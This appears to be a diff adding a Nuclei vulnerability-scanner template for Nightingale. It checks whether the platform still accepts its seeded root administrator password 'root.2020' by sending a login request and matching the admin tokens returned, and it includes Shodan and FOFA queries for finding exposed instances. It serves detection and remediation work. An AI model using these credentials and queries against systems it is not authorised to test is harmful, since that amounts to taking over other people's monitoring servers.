@@ -1,0 +1,53 @@
+id: nightingale-default-login
+
+info:
+  name: Nightingale - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Nightingale contains a default login caused by every new installation seeding the root administrator account with the fixed password root.2020 without forcing a change, letting attackers log in with full administrator rights.
+  impact: |
+    Attackers can manage data sources, alert rules, notification channels, users and teams, leading to full control of the monitoring platform.
+  remediation: |
+    Change the password of the root account after installation, or disable it and use LDAP, OIDC or another SSO login.
+  reference:
+    - https://github.com/ccfos/nightingale/blob/v9.3.0/README.md
+    - https://github.com/ccfos/nightingale/blob/v9.3.0/docker/initsql/a-n9e.sql
+    - https://github.com/ccfos/nightingale/blob/v9.3.0/pkg/ormx/database_init.go
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: ccfos
+    product: nightingale
+    shodan-query: http.html:"Loading Nightingale"
+    fofa-query: body="Loading Nightingale"
+  tags: nightingale,n9e,default-login
+
+variables:
+  username: "root"
+  password: "root.2020"
+
+http:
+  - raw:
+      - |
+        POST /api/n9e/auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"{{username}}","password":"{{password}}"}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "\"access_token\"", "\"refresh_token\"", "\"roles\":[\"Admin\"]", "\"admin\":true")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4b0a00483046022100891be6ae8a047c0e198a4283aec021faaf180e9311585e0cfe6225e02d1fedf20221008a32780cb2d99d399a7dc450afe3de1c6d90c5a603538d4427adfa80b59ffbe4:922c64590222798bb761d5b6d8e72950
